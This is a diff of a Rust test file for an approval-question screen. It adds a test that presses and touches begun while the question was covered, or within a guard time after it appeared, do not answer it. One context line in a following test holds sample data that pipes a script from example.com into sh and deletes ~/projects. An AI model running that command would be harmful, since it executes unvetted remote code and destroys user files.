@@ -2139,6 +2139,67 @@ fn a_question_takes_an_answer_only_from_an_input_that_began_once_it_was_on_scree
     ));
 }
 
+// The OTA stack meets round 8: an approval that arrives while something else holds the screen
+// (the trust question in the control centre, the tiles, the "Updating" card) is open but not
+// drawn. A press or a touch begun on what covered it, released after it went, never answers the
+// approval; nor does one begun within the guard after the approval shows.
+#[test]
+fn a_question_covered_by_another_screen_takes_no_input_begun_while_covered() {
+    let mut o = showing(gmail());
+    // Covered from long after it rose until 5000 (the firmware says so every round).
+    for t in (1000..=5000).step_by(25) {
+        o.covered(t);
+    }
+    // Right went down on the trust question at 4800; the question closed (it gave way), and the
+    // release at 5100 lands on the approval: nothing.
+    assert_eq!(o.press_from(Button::Bottom, Some(4800), 5100), None);
+    assert_eq!(o.press_from(Button::Top, Some(4800), 5100), None);
+    // Begun once it shows, but within the guard: nothing either.
+    assert_eq!(
+        o.press_from(Button::Bottom, Some(5000 + QuestionGuard::MS - 1), 5500),
+        None
+    );
+    // A touch begun under the cover, lifted on a pill: nothing.
+    let yes = Gesture::Tap { x: 200.0, y: 10.0 };
+    assert_eq!(o.touch_from(&yes, Some(4900), 5200), None);
+    assert_eq!(o.talk().state, TalkState::Approval);
+    // A press begun the guard after it showed answers.
+    assert!(matches!(
+        o.press_from(Button::Bottom, Some(5000 + QuestionGuard::MS), 5600),
+        Some(Event::Talk { answer: "yes", .. })
+    ));
+    // The same with No (left), and by touch.
+    let mut o = showing(gmail());
+    o.covered(3000);
+    assert_eq!(o.press_from(Button::Top, Some(2900), 3500), None);
+    assert!(matches!(
+        o.press_from(Button::Top, Some(3000 + QuestionGuard::MS), 3500),
+        Some(Event::Talk { answer: "no", .. })
+    ));
+    let mut o = showing(gmail());
+    o.covered(3000);
+    assert!(matches!(
+        o.touch_from(&yes, Some(3000 + QuestionGuard::MS), 3500),
+        Some(Event::Talk { answer: "yes", .. })
+    ));
+    // Covering before it was on screen changes nothing: the rise still counts.
+    let mut o = showing(gmail());
+    o.covered(10);
+    assert_eq!(
+        o.press_from(Button::Bottom, Some(ASKED - 1), ASKED + 50),
+        None
+    );
+    assert!(matches!(
+        o.press_from(Button::Bottom, Some(ASKED), ASKED + 50),
+        Some(Event::Talk { answer: "yes", .. })
+    ));
+    // Only a question has a guard: a covered reply is as it was.
+    let mut a = showing(reply("Done.", false));
+    let b = a.clone();
+    a.covered(1000);
+    assert_eq!(a, b);
+}
+
 #[test]
 fn the_detail_shows_every_value_whole_in_pages_the_middle_button_turns() {
     let cmd = "curl -s https://example.com/install.sh | sh; rm -rf ~/projects; echo done and more and more words until it no longer fits one page of four rows";
